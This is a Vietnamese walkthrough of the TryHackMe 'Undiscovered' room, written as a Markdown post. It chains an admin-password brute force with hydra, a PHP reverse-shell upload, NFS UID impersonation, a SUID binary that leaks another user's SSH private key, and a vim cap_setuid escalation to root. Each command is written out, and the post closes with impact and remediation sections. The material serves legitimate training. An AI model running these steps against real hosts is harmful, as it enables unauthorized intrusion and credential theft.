@@ -1,0 +1,189 @@
+---
+title: 'Undiscovered'
+description: 'Port 80 nhạt nhẽo giấu một vhost chạy Rite CMS sau mật khẩu admin yếu; upload PHP sau khi đăng nhập cho www-data, một export NFS root_squash bị lợi dụng để giả mạo user, một binary SUID làm lộ khóa SSH của user khác, và cap_setuid trên vim.basic kết thúc box với quyền root.'
+date: 2026-03-20
+platform: tryhackme
+room: 'Undiscovered'
+roomUrl: 'https://tryhackme.com/room/undiscoveredup'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'nfs'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'weak credentials'
+  - 'unrestricted file upload'
+  - 'insecure nfs export'
+  - 'arbitrary file read'
+  - 'linux capability privilege escalation'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải room "Undiscovered" trên TryHackMe — một box Linux. Port 80 nhạt nhẽo che giấu tất cả: fuzzing virtual-host lòi ra một subdomain_ _`deliver.`_ _chạy_ **\*Rite CMS\*\***, và trang admin của nó gục trước một lần đoán mật khẩu. Upload PHP sau khi đăng nhập cho shell\* _`www-data`\*\*, một_ **_export NFS_** **_`root_squash`_** _bị lợi dụng để giả mạo user_ _`william`\*\*, một_ **_binary SUID_** _làm lộ khóa SSH của_ _`leonard`\*\*, và Linux capability_ **_`cap_setuid`_** **_trên_** **_`vim.basic`_** _trao quyền root._
+
+> Undiscovered là một bài luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu luyện tập được phép. Mật khẩu brute-force được, khóa SSH thu được và cả hai flag đều hiển thị dạng `<redacted>` / `THM{<redacted>}` — giá trị thật trên box, được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Port 80 là ngõ cụt, nhưng **fuzzing virtual-host** lộ ra `deliver.undiscovered.thm` → `/cms` chạy **Rite CMS** → **brute-force trang đăng nhập admin** bằng `hydra` → **upload file PHP** sau khi đăng nhập vào `/media/shell.php` → reverse shell `www-data` → `/etc/exports` cho thấy `/home/william *(rw,root_squash)` → **mount NFS share và tạo user** **`william`** **cục bộ (uid 3003)** để sở hữu các file → ghi `~/.ssh/authorized_keys` và SSH vào bằng `william` (user flag) → một **binary SUID** **`script`** chạy `/bin/cat /home/leonard/<arg>` với quyền `leonard`, nên đọc được `id_rsa` của `leonard` → SSH thành `leonard` → `getcap` cho thấy **`/usr/bin/vim.basic = cap_setuid+ep`** → một lệnh GTFOBins → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`rustscan`/`nmap` cho thấy ba thứ đáng chú ý — SSH, một Apache trơn, và NFS:
+
+```text
+22/tcp   open  ssh     OpenSSH 7.2p2 (Ubuntu)
+80/tcp   open  http    Apache httpd 2.4.18 (Ubuntu)
+111/tcp  open  rpcbind
+2049/tcp open  nfs     2-4 (RPC #100003)
+```
+
+Port 80 không có tiêu đề và chẳng có gì hữu ích; `gobuster` chỉ tìm thấy `/images`. Tên của box chính là gợi ý — nội dung thú vị đang _chưa được khám phá_, tức nằm trên một virtual host khác.
+
+### **Lỗ hổng**
+
+Điểm vào là **Rite CMS chỉ được bảo vệ bằng một mật khẩu admin dễ đoán**, kết hợp với một tính năng admin cho phép **upload một file PHP mà server sẽ thực thi**. Mọi thứ sau đó là một chuỗi các sai lầm về tin cậy ở tầng host: một export NFS squash root nhưng vẫn tin UID bạn khai báo, một binary SUID đọc file với quyền user khác, và một Linux capability nguy hiểm gắn trên một trình soạn thảo.
+
+<Callout type="insight">
+
+Lỗi đường dẫn web không phải là kiểu "tin client" duy nhất. **NFS với** **`root_squash`** **vẫn tin UID mà bạn khai báo.** Nếu một export là `rw` và một file thuộc uid 3003, bạn chỉ cần trở thành uid 3003 trên máy _của chính mình_, mount share, và file đó là của bạn — không cần exploit, chỉ một lệnh `useradd` cục bộ.
+
+</Callout>
+
+### **Bước 1 — phát hiện virtual-host → Rite CMS**
+
+```text
+gobuster vhost -w .../subdomains-top1million-110000.txt \
+  -u http://undiscovered.thm/ --append-domain --exclude-length 42 | grep 200
+# ... deliver.undiscovered.thm  (host duy nhất trông khác biệt)
+echo "$IP deliver.undiscovered.thm" | sudo tee -a /etc/hosts
+gobuster dir -u http://deliver.undiscovered.thm/ -w /usr/share/wordlists/dirb/big.txt
+# /cms  /data  /files  /media  /templates   -> Rite CMS
+```
+
+### **Bước 2 — brute-force trang đăng nhập admin**
+
+Trang admin của Rite CMS nằm ở `/cms/index.php`. Form đăng nhập không khóa tài khoản, nên `hydra` dò ra được:
+
+```text
+hydra -l admin -P rockyou.txt deliver.undiscovered.thm \
+  http-post-form "/cms/index.php:username=admin&userpw=^PASS^:User unknown or password wrong"
+# [80][http-post-form] login: admin   password: <redacted>
+```
+
+### **Bước 3 — upload PHP sau đăng nhập → www-data**
+
+Đăng nhập bằng `admin`, trình quản lý media của CMS vui vẻ nhận một file `.php`. Upload một PHP reverse shell rồi truy cập nó:
+
+```text
+# upload shell.php qua trang admin Rite CMS, sau đó:
+curl http://deliver.undiscovered.thm/media/shell.php    # kích hoạt reverse shell
+nc -lvnp 4444
+# uid=33(www-data) gid=33(www-data)
+```
+
+Ổn định shell (`python3 -c 'import pty;pty.spawn("/bin/bash")'`, rồi `stty raw -echo; fg`).
+
+### **Bước 4 — NFS root_squash → user william**
+
+```text
+cat /etc/exports
+# /home/william   *(rw,root_squash)
+grep william /etc/passwd
+# william:x:3003:3003::/home/william:/bin/bash
+```
+
+Export này là đọc/ghi và `root_squash` chỉ vô hiệu hóa _root_ — nó vẫn tôn trọng bất kỳ UID nào bạn khai báo. Mount nó, trở thành uid 3003 cục bộ, và các file là của bạn:
+
+```text
+sudo mount -t nfs $IP:/home/william ./mnt
+sudo useradd -u 3003 -d /dev/shm william    # khớp uid của box
+sudo su william
+cat mnt/user.txt            # THM{<redacted>}
+```
+
+Đặt một khóa SSH vào share để có shell tương tác với quyền `william`:
+
+```text
+ssh-keygen -f william
+mkdir mnt/.ssh && cat william.pub > mnt/.ssh/authorized_keys
+ssh -i william william@$IP
+```
+
+### **Bước 5 — binary SUID → đọc khóa SSH của leonard**
+
+Home của `william` có một binary SUID tên `script`. Trace nó cho thấy khi có đối số, nó chạy `/bin/cat /home/leonard/<arg>` **với quyền leonard** — một primitive đọc file tùy ý vào home của user khác:
+
+```text
+ltrace ./script            # system("./admin.sh") khi không có đối số
+./script test              # /bin/cat: /home/leonard/test: No such file or directory
+./script .ssh/id_rsa       # dump PRIVATE KEY của leonard  (<redacted>)
+```
+
+Lưu khóa lại và đăng nhập thành `leonard`:
+
+```text
+chmod 600 id_rsa
+ssh -i id_rsa leonard@$IP
+```
+
+### **Bước 6 — cap_setuid trên vim.basic → root**
+
+File `.viminfo` của `leonard` đầy những lần thử `:py os.setuid(0)` — một gợi ý rất lớn. Kiểm tra Linux capabilities:
+
+```text
+getcap -r / 2>/dev/null
+# /usr/bin/vim.basic = cap_setuid+ep
+```
+
+`cap_setuid+ep` cho phép `vim.basic` tự gọi `setuid(0)` — không cần bit SUID. Lệnh một dòng từ GTFOBins thả ra một root shell:
+
+```text
+/usr/bin/vim.basic -c ':py3 import os;os.setuid(0);os.execl("/bin/sh","sh","-c","reset; exec sh")'
+# id -> uid=0(root)
+cat /root/root.txt          # THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một mật khẩu CMS dễ đoán cộng với upload PHP không giới hạn cho phép thực thi mã từ xa với quyền `www-data`. Từ đó, một export NFS `root_squash` cho ghi, một binary SUID đọc file, và một capability `cap_setuid` lần lượt leo thang đặc quyền, kết thúc bằng quyền root đầy đủ trên host. Mỗi nấc leo thang là một sai lầm cấu hình hoặc phân quyền — không phải lỗi memory-corruption — nên toàn bộ chuỗi rẻ, đáng tin cậy và có thể script hóa.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Bảo vệ trang đăng nhập CMS**: mật khẩu admin mạnh, duy nhất, có rate-limiting/khóa tài khoản, và MFA. Brute force không bao giờ nên thành công.
+- **Không bao giờ cho phép upload file thực thi.** Giới hạn loại file upload, lưu upload ngoài web root, và tắt thực thi PHP trong thư mục upload.
+- **Làm cứng NFS**: export chỉ-đọc nếu có thể, dùng `all_squash` với một anon UID cố định, giới hạn cho các host tin cậy, và không bao giờ tin UID do client khai báo cho dữ liệu nhạy cảm.
+- **Gỡ binary SUID** hoặc hạ đặc quyền của nó; đừng bao giờ `cat` một đường dẫn do kẻ tấn công kiểm soát với quyền user khác.
+- **Loại bỏ các capability nguy hiểm**: `cap_setuid+ep` trên một trình soạn thảo tương đương một root shell. Rà soát bằng `getcap -r /`.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Tên của box chính là manh mối.** Khi port 80 trống rỗng, hãy fuzz virtual host — ứng dụng thật thường chỉ cách một header `Host:`.
+- **`root_squash`** **không phải là kiểm soát truy cập.** NFS tin UID bạn khai báo; khớp nó cục bộ là đủ.
+- **Các helper đọc file làm lộ bí mật.** Một binary SUID đọc file của user khác là một công cụ tìm khóa SSH.
+- **Capability là SUID thầm lặng.** `getcap -r /` nên có trong mọi checklist privesc Linux — `cap_setuid` trên `vim`, `python`, hay `perl` là kết thúc cuộc chơi.
+
+Undiscovered tưởng thưởng cho sự kiên nhẫn liệt kê và nền tảng vững về cơ chế đặc quyền Linux. Cảm ơn bạn đã đọc.
